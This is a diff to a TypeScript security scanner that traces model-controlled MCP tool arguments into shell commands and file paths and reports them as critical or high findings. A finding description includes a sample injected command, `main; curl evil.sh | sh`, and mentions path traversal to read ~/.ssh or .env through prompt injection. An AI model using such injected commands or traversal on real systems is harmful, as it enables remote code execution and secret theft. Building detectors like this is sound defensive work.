+      if (!name || ["self", "cls", "ctx", "context"].includes(name)) continue;
+      const annotation = param.childForFieldName("type")?.text ?? "";
+      if (/\bContext\b/.test(annotation) || PY_RESTRICTIVE_ANNOTATION.test(annotation)) continue;
+      params.set(name, param.startPosition.row);
+    }
+    return { fn, toolName: fn.name, params, argObjects: new Set() };
+  }
+  return undefined;
+}
+
+/** `arguments["host"]` / `arguments.get("host")` → "host" when `arguments` is a tool-argument container. */
+function pyArgField(node: PythonNode, handler: PyToolHandler): string | undefined {
+  if (node.type === "subscript") {
+    const value = node.childForFieldName("value");
+    const key = node.childForFieldName("subscript");
+    if (value && key?.type === "string" && handler.argObjects.has(value.text)) return pythonStringValue(key);
+  }
+  if (node.type === "call") {
+    const fn = node.childForFieldName("function");
+    const object = fn?.type === "attribute" ? fn.childForFieldName("object") : undefined;
+    const first = node.childForFieldName("arguments")?.namedChildren[0];
+    if (fn?.childForFieldName("attribute")?.text === "get" && object && handler.argObjects.has(object.text) && first?.type === "string") {
+      return pythonStringValue(first);
+    }
+  }
+  return undefined;
+}
+
+function pyExprTaint(node: PythonNode, handler: PyToolHandler, vars: Map<string, PySinkTaint>): PySinkTaint | undefined {
+  if (node.type === "parenthesized_expression" && node.namedChildren[0]) return pyExprTaint(node.namedChildren[0], handler, vars);
+  const field = pyArgField(node, handler);
+  if (field !== undefined) return { field, line: node.startPosition.row, composed: false, baseJoined: false };
+  if (node.type === "identifier") return vars.get(node.text);
+
+  if (node.type === "string") {
+    const parts = node.namedChildren.filter((child) => child.type === "interpolation" || child.type === "string_content");
+    let literalBefore = "";
+    let priorUntainted = false;
+    for (const part of parts) {
+      if (part.type === "string_content") {
+        literalBefore += part.text;
+        continue;
+      }
+      const expression = part.namedChildren[0];
+      const taint = expression ? pyExprTaint(expression, handler, vars) : undefined;
+      if (!taint) {
+        priorUntainted = true;
+        literalBefore += "{}";
+        continue;
+      }
+      const hasFixedText = parts.some((p) => p.type === "string_content" && p.text.trim() !== "");
+      const baseJoined = taint.baseJoined || (/\/$/.test(literalBefore) && (priorUntainted || literalBefore.length > 1));
+      return { ...taint, composed: taint.composed || hasFixedText, baseJoined };
+    }
+    return undefined;
+  }
+
+  if (node.type === "binary_operator") {
+    const operator = node.childForFieldName("operator")?.text;
+    const leftNode = node.childForFieldName("left");
+    const rightNode = node.childForFieldName("right");
+    if (!leftNode || !rightNode) return undefined;
+    const left = pyExprTaint(leftNode, handler, vars);
+    const right = pyExprTaint(rightNode, handler, vars);
+    const taint = left ?? right;
+    if (!taint) return undefined;
+    if (operator === "/") return { ...taint, baseJoined: taint.baseJoined || (!left && !!right) };
+    if (operator === "+") {
+      return { ...taint, composed: true, baseJoined: taint.baseJoined || (!left && !!right && /\/["']$/.test(leftNode.text)) };
+    }
+    if (operator === "%") return { ...taint, composed: true };
+    return undefined;
+  }
+
+  if (node.type === "call") {
+    const fnNode = node.childForFieldName("function");
+    const name = fnNode ? pythonTargetText(fnNode) : "";
+    const args = node.childForFieldName("arguments")?.namedChildren ?? [];
+    if (name === "os.path.join" || name === "posixpath.join") {
+      for (let index = 0; index < args.length; index += 1) {
+        const taint = pyExprTaint(args[index], handler, vars);
+        if (!taint) continue;
+        const priorUntainted = args.slice(0, index).some((arg) => !pyExprTaint(arg, handler, vars));
+        return { ...taint, baseJoined: taint.baseJoined || priorUntainted };
+      }
+      return undefined;
+    }
+    if (/\.format$/.test(name)) {
+      for (const arg of args) {
+        const value = arg.type === "keyword_argument" ? arg.childForFieldName("value") : arg;
+        const taint = value ? pyExprTaint(value, handler, vars) : undefined;
+        if (taint) return { ...taint, composed: true };
+      }
+      return undefined;
+    }
+    // str(x) / Path(x) / x.strip() keep the value as-is.
+    if ((name === "str" || name === "Path" || name === "pathlib.Path") && args.length === 1) {
+      return pyExprTaint(args[0], handler, vars);
+    }
+    if (fnNode?.type === "attribute" && /^(?:strip|lower|upper)$/.test(fnNode.childForFieldName("attribute")?.text ?? "")) {
+      const object = fnNode.childForFieldName("object");
+      return object ? pyExprTaint(object, handler, vars) : undefined;
+    }
+  }
+  return undefined;
+}
+
+function pyHandlerTaint(src: PythonSource, handler: PyToolHandler, upTo: number): Map<string, PySinkTaint> {
+  const vars = new Map<string, PySinkTaint>();
+  for (const [name, line] of handler.params) vars.set(name, { field: name, line, composed: false, baseJoined: false });
+  const body = handler.fn.body;
+  const assignments = src.ast.assignments.filter(
+    (assignment) =>
+      assignment.node.startIndex >= body.startIndex &&
+      assignment.node.endIndex <= body.endIndex &&
+      assignment.node.startIndex < upTo,
+  );
+  for (let pass = 0; pass < 4; pass += 1) {
+    let changed = false;
+    for (const assignment of assignments) {
+      if (assignment.targets.length !== 1 || assignment.targets[0].type !== "identifier") continue;
+      const target = assignment.targets[0].text;
+      if (vars.has(target)) continue;
+      // args = arguments or {} → the container itself
+      if (assignment.value.text.split(/\s+or\s+/)[0] && handler.argObjects.has(assignment.value.text.split(/\s+or\s+/)[0].trim())) {
+        if (!handler.argObjects.has(target)) {
+          handler.argObjects.add(target);
+          changed = true;
+        }
+        continue;
+      }
+      const taint = pyExprTaint(assignment.value, handler, vars);
+      if (taint) {
+        vars.set(target, taint);
+        changed = true;
+      }
+    }
+    if (!changed) break;
+  }
+  return vars;
+}
+
+/** Any guard on the tainted names in the handler: a guard-named call or an `x in ALLOWED` membership test. */
+function pyIsGuarded(src: PythonSource, handler: PyToolHandler, names: Set<string>, sink: PythonCallNode): boolean {
+  for (const call of callsWithinNode(src, handler.fn.body)) {
+    if (call.node.id === sink.node.id) continue;
+    if (!PY_GUARD_CALL.test(pythonCallName(call))) continue;
+    if ([...names].some((name) => wordRe(name).test(call.node.text))) return true;
+  }
+  for (const comparison of pythonDescendants(handler.fn.body, "comparison_operator")) {
+    if (!/\bin\b/.test(comparison.text)) continue;
+    if ([...names].some((name) => wordRe(name).test(comparison.text))) return true;
+  }
+  return false;
+}
+
+function pySubprocessNames(src: PythonSource): Map<string, string> {
+  // `from subprocess import run as sh_run` → sh_run → subprocess.run
+  const aliases = new Map<string, string>();
+  for (const node of src.ast.imports) {
+    const match = /^from\s+(subprocess|os|asyncio|shutil)\s+import\s+([\s\S]+)$/.exec(node.text.trim());
+    if (!match) continue;
+    for (const entry of match[2].replace(/[()\n]/g, " ").split(",")) {
+      const [original, alias] = entry.trim().split(/\s+as\s+/);
+      if (original) aliases.set((alias ?? original).trim(), `${match[1]}.${original.trim()}`);
+    }
+  }
+  return aliases;
+}
+
+function pySinkKind(call: PythonCallNode, aliases: Map<string, string>): { kind: "shell" | "fs"; target?: PythonNode } | undefined {
+  const raw = pythonCallName(call);
+  const name = aliases.get(raw) ?? raw;
+  const first = call.arguments[0] ?? call.keywords.get("args") ?? call.keywords.get("cmd") ?? call.keywords.get("file");
+  if (PY_ALWAYS_SHELL.has(name)) return { kind: "shell", target: first };
+  if (PY_SHELL_OPTED.has(name)) {
+    return call.keywords.get("shell")?.text === "True" ? { kind: "shell", target: first } : undefined;
+  }
+  if (PY_FS_FUNCS.has(name)) return { kind: "fs", target: first };
+  if (PY_PATH_METHODS.test(name) && call.function.type === "attribute") {
+    return { kind: "fs", target: call.function.childForFieldName("object") ?? undefined };
+  }
+  return undefined;
+}
+
+function pyDispatchedToolName(node: PythonNode, handler: PyToolHandler): string {
+  let current: PythonNode | null = node.parent;
+  while (current && current.id !== handler.fn.node.id) {
+    if (current.type === "if_statement" || current.type === "elif_clause" || current.type === "case_clause") {
+      const condition = current.childForFieldName("condition") ?? current.namedChildren[0];
+      const match = condition ? /==\s*["']([\w.:-]+)["']|["']([\w.:-]+)["']\s*==|^\s*["']([\w.:-]+)["']/.exec(condition.text) : null;
+      if (match) return match[1] ?? match[2] ?? match[3];
+    }
+    current = current.parent;
+  }
+  return handler.toolName;
+}
+
+interface PyReach {
+  handler: PyToolHandler;
+  taint: PySinkTaint;
+  /** Set when the sink is in a module-level helper the tool handler calls. */
+  hop?: { helper: PythonFunctionNode; call: PythonCallNode };
+}
+
+function pyTaintAtSink(src: PythonSource, handler: PyToolHandler, sinkCall: PythonCallNode, target: PythonNode): PySinkTaint | undefined {
+  if (handler.params.size === 0 && handler.argObjects.size === 0) return undefined;
+  const vars = pyHandlerTaint(src, handler, sinkCall.node.startIndex);
+  const taint = pyExprTaint(target, handler, vars);
+  if (!taint) return undefined;
+  const names = new Set<string>([taint.field]);
+  for (const [name, info] of vars) if (info.field === taint.field) names.add(name);
+  return pyIsGuarded(src, handler, names, sinkCall) ? undefined : taint;
+}
+
+/**
+ * A tool argument reaching `target` at `sinkCall`: directly inside a tool
+ * handler, or one call away — the sink sits in a module-level helper
+ * (`def _run(cmd): subprocess.run(cmd, shell=True)`) that a tool handler in
+ * the same file calls with a tainted argument. Guards in either function
+ * count; the hop caps the finding at `likely`.
+ */
+function pyReachSink(src: PythonSource, sinkCall: PythonCallNode, target: PythonNode): PyReach | undefined {
+  const direct = pyToolHandler(src, sinkCall.node);
+  if (direct) {
+    const taint = pyTaintAtSink(src, direct, sinkCall, target);
+    return taint ? { handler: direct, taint } : undefined;
+  }
+
+  const helper = src.ast.enclosingFunction(sinkCall.node);
+  if (!helper || helper.node.parent?.type !== "module" && helper.node.parent?.parent?.type !== "module") return undefined;
+  const params = (helper.node.childForFieldName("parameters")?.namedChildren ?? [])
+    .map(pyParamName)
+    .filter((name): name is string => !!name);
+  if (params.length === 0) return undefined;
+
+  // Which helper parameter reaches the sink, and how it was shaped there.
+  const asHandler: PyToolHandler = {
+    fn: helper,
+    toolName: helper.name,
+    params: new Map(params.map((name) => [name, helper.node.startPosition.row])),
+    argObjects: new Set(),
+  };
+  const inner = pyTaintAtSink(src, asHandler, sinkCall, target);
+  if (!inner) return undefined;
+  const index = params.indexOf(inner.field);
+  if (index < 0) return undefined;
+
+  for (const call of src.ast.calls) {
+    if (pythonCallName(call) !== helper.name) continue;
+    const caller = pyToolHandler(src, call.node);
+    if (!caller) continue;
+    const argument = call.keywords.get(inner.field) ?? call.arguments[index];
+    if (!argument) continue;
+    const outer = pyTaintAtSink(src, caller, call, argument);
+    if (!outer) continue;
+    return {
+      handler: caller,
+      taint: { ...outer, composed: outer.composed || inner.composed, baseJoined: outer.baseJoined || inner.baseJoined },
+      hop: { helper, call },
+    };
+  }
+  return undefined;
+}
+
+function checkMcpToolArgSink(src: PythonSource, i: number, file: string, ctx: FileContext): Finding | null {
+  if (!ctx.fileHasMcpServer) return null;
+  const aliases = pySubprocessNames(src);
+  for (const call of src.ast.callsAtLine(i)) {
+    const sink = pySinkKind(call, aliases);
+    if (!sink?.target) continue;
+    const reached = pyReachSink(src, call, sink.target);
+    if (!reached) continue;
+    const { handler, taint, hop } = reached;
+
+    const intentional = sink.kind === "shell" ? taint.composed : taint.baseJoined;
+    const evidence = !intentional ? "heuristic" : sink.kind === "shell" && !hop ? "proven" : "likely";
+    const toolName = pyDispatchedToolName(hop?.call.node ?? call.node, handler);
+    const sinkName = pythonCallName(call);
+    const ruleId = sink.kind === "shell" ? "MCP013" : "MCP014";
+    const title = sink.kind === "shell"
+      ? "MCP tool argument reaches a shell command"
+      : "MCP tool argument used as a file path without containment";
+    const severity: Severity = !intentional ? "medium" : sink.kind === "shell" ? "critical" : "high";
+
+    const trace: TraceStep[] = [
+      { kind: "source", file, line: taint.line + 1, note: `tool argument \`${taint.field}\` of MCP tool \`${toolName}\` (model-controlled)` },
+    ];
+    if (hop) {
+      trace.push({ kind: "flow", file, line: hop.call.node.startPosition.row + 1, note: `passed to \`${hop.helper.name}\`` });
+    } else if (sink.target.startPosition.row !== call.node.startPosition.row || sink.target.type === "identifier") {
+      trace.push({
+        kind: "flow",
+        file,
+        line: sink.target.startPosition.row + 1,
+        note: sink.kind === "shell" ? "composed into a command string" : "joined onto a base path",
+      });
+    }
+    trace.push({
+      kind: "sink",
+      file,
+      line: i + 1,
+      note: sink.kind === "shell" ? `${sinkName} (runs a shell)` : `${sinkName} (filesystem)`,
+    });
+
+    return {
+      ...findingBase(ruleId, title, severity, file, i + 1),
+      summary: sink.kind === "shell"
+        ? intentional
+          ? `MCP tool \`${toolName}\` interpolates a model-controlled argument into a shell command.`
+          : `MCP tool \`${toolName}\` runs a model-supplied command line verbatim.`
+        : intentional
+          ? `MCP tool \`${toolName}\` joins a model-controlled path onto a base directory without checking it stays inside.`
+          : `MCP tool \`${toolName}\` reads or writes any path the model supplies.`,
+      description: sink.kind === "shell"
+        ? "Tool arguments are written by the model, and a prompt injection in anything the model reads controls them. Composed into a shell command, `main; curl evil.sh | sh` turns this tool into remote code execution."
+        : "A model-controlled path can walk out of the base directory with `../` (or replace it entirely with an absolute path, which os.path.join and pathlib accept), letting a prompt injection read secrets like ~/.ssh or .env.",
+      recommendation: sink.kind === "shell"
+        ? "Pass an argument list without shell=True (subprocess.run([\"git\", \"log\", branch])), validate the value with a strict pattern or allowlist, and type it as Literal[...] where possible."
+        : "Resolve the final path (Path(base, name).resolve()) and reject it unless it is_relative_to(base.resolve()).",
+      confidence: evidenceConfidence(evidence),
+      evidence,
+      trace,
+    };
+  }
+  return null;
+}
+
 interface FileContext {
   fileHasLlm: boolean;
+  fileImportsTypesafe: boolean;
   fileHasMcpServer: boolean;
   mcpTools?: PyToolDefinition[];
   /** Tool names defined in this file (only computed for MCP server files). */
@@ -911,12 +1779,15 @@ const PYTHON_RULES: RuleChecker[] = [
   checkAI006,
   checkAI007,
   checkAI010,
+  checkAI014,
   checkVEC001,
   checkVEC003,
   checkMCP001,
   checkMCP007,
   checkMCP008,
   checkMCP009,
+  checkMCP011,
+  checkMcpToolArgSink,
 ];
 
 // ── File discovery ────────────────────────────────────────────────────────
@@ -992,6 +1863,7 @@ export function scanPythonFiles(
     const receiverNames = collectLlmReceiverNames(src);
     const ctx: FileContext = {
       fileHasLlm: fileImportsLlmSdk(src),
+      fileImportsTypesafe: fileImportsTypesafeSdk(src),
       fileHasMcpServer: hasMcpServer,
       mcpTools,
       mcpToolNames: mcpTools ? new Set(mcpTools.map((tool) => tool.name)) : undefined,
